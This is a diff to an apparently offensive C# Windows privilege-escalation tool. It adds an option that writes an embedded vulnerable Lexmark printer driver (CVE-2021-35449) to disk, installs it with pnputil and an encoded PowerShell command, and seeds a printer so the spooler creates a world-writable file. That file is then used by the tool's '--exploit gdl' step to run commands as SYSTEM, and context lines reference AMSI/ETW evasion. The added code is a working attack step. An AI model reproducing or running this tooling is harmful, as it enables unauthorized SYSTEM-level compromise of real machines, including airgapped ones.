@@ -105,6 +105,9 @@ BYOVD DELIVERY (bring your own vulnerable driver — target-side step)
               spooler downloads+installs its vulnerable driver (Concealed Position style:
               Lexmark / Canon TR150 / Ricoh PCL6). Chain with --exploit gdl to exploit it.
   --byovd-creds user:pass    store SMB creds (cmdkey) for the --byovd connection.
+  --install-driver acid      install the EMBEDDED Lexmark driver (ACIDDAMAGE) locally —
+              for airgapped targets with no print server. Requires admin (pnputil writes
+              to the driver store). Chain with --exploit gdl.
 
 HANDOFF (run as SYSTEM after exploitation)
   --command <cmd>    command to run as SYSTEM (default: whoami /all)
@@ -338,6 +341,14 @@ NOTES
         {
             Say("=== BYOVD remote delivery ===");
             ByovdDelivery(opts.Byovd, opts.ByovdCreds);
+            Say("");
+        }
+
+        // ---- Embedded BYOVD driver install (airgapped) ----
+        if (opts.InstallDriver != null)
+        {
+            Say("=== Embedded BYOVD driver install (airgapped) ===");
+            InstallEmbeddedDriver(opts.InstallDriver);
             Say("");
         }
 
@@ -954,6 +965,87 @@ NOTES
         }
     }
 
+    // ---- Embedded BYOVD driver install (airgapped: no print server / no internet) ----
+    // Installs the embedded Lexmark Universal v2 (ACIDDAMAGE / CVE-2021-35449) driver
+    // locally: expand CAB -> pnputil /add-driver -> Add-PrinterDriver. Requires admin
+    // (pnputil writes to the driver store). Chain with `--exploit gdl`.
+    static bool InstallEmbeddedDriver(string which)
+    {
+        if (!which.Equals("acid", StringComparison.OrdinalIgnoreCase) &&
+            !which.Equals("lexmark", StringComparison.OrdinalIgnoreCase))
+        {
+            Say($"[!] unknown embedded driver '{which}' (known: acid / lexmark)");
+            return false;
+        }
+        try
+        {
+            string dir = @"C:\Users\Public\spk" + Sfx;
+            Directory.CreateDirectory(dir);
+            string cabPath = Path.Combine(dir, "LMUD1o40.cab");
+            Say("  [*] writing embedded Lexmark driver CAB ...");
+            File.WriteAllBytes(cabPath, Drivers.LexmarkCab);
+
+            Say("  [*] expanding CAB ...");
+            RunCmd("expand.exe \"" + cabPath + "\" -F:* \"" + dir + "\"");
+
+            Say("  [*] pnputil /add-driver (requires admin) ...");
+            int rc = RunCmd("pnputil /add-driver \"" + Path.Combine(dir, "LMUD1o40.inf") + "\" /install");
+            Say($"      pnputil exit code = {rc}");
+
+            Say("  [*] Add-PrinterDriver ...");
+            RunCmd("powershell -nop -enc " + PsEnc("Add-PrinterDriver -Name 'Lexmark Universal v2' -ErrorAction SilentlyContinue"));
+
+            // verify
+            bool installed = GetPrinterDrivers().Exists(d => d.IndexOf("Lexmark", StringComparison.OrdinalIgnoreCase) >= 0);
+            Say(installed
+                ? "  [+] embedded Lexmark driver installed"
+                : "  [-] driver did not appear in the driver list (pnputil may have failed).");
+
+            // seed a printer so the spooler generates the world-writable GDL
+            // (C:\ProgramData\Lexmark Universal v2\Universal Color Laser.gdl)
+            if (installed)
+            {
+                Say("  [*] seeding printer to generate the GDL ...");
+                var pi = new PRINTER_INFO_2();
+                pi.pDriverName = "Lexmark Universal v2";
+                pi.pPrinterName = "seed" + Sfx;
+                pi.pPortName = "LPT1:";
+                pi.pPrintProcessor = "WinPrint";
+                pi.pDatatype = "RAW";
+                pi.Attributes = 0x00001000 + 0x00000020;
+                IntPtr h = AddPrinter(null, 2, ref pi);
+                if (h != IntPtr.Zero) { System.Threading.Thread.Sleep(1500); DeletePrinter(h); }
+                string gdl = Path.Combine(GDL_DIR, GDL_FILE);
+                Say(File.Exists(gdl)
+                    ? "  [+] GDL generated (now run --exploit gdl)"
+                    : "  [-] GDL not generated (was the driver installed?); still try --exploit gdl.");
+            }
+
+            // clean up the extracted CAB dir (the installed driver + ProgramData GDL remain)
+            try { Directory.Delete(dir, true); } catch { }
+            return installed;
+        }
+        catch (Exception e)
+        {
+            Say($"[!] install-driver failed: {e.Message}");
+            return false;
+        }
+    }
+
+    static int RunCmd(string cmdline)
+    {
+        try
+        {
+            var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c " + cmdline);
+            psi.CreateNoWindow = true;
+            psi.UseShellExecute = false;
+            var p = System.Diagnostics.Process.Start(psi);
+            p.WaitForExit(60000);
+            return p.ExitCode;
+        }
+        catch { return -1; }
+    }
+
     // =====================================================================
     // Evasion (AMSI/ETW patch, in-process — lab-grade; see notes)
     // =====================================================================
@@ -1394,6 +1486,7 @@ NOTES
         public string Scan;      // CIDR for remote detection (null = none)
         public string Byovd;     // "\\server\share" remote printer (BYOVD delivery)
         public string ByovdCreds; // "user:pass" for the SMB connection
+        public string InstallDriver; // "acid"/"lexmark" — install embedded BYOVD driver locally
     }
 
     static Opts ParseArgs(string[] a)
@@ -1429,6 +1522,9 @@ NOTES
                     break;
                 case "--byovd-creds":
                     if (i + 1 < a.Length) o.ByovdCreds = a[++i];
+                    break;
+                case "--install-driver":
+                    if (i + 1 < a.Length) o.InstallDriver = a[++i];
                     break;
                 case "--exploit":
                     if (i + 1 < a.Length) o.Exploit = a[++i];
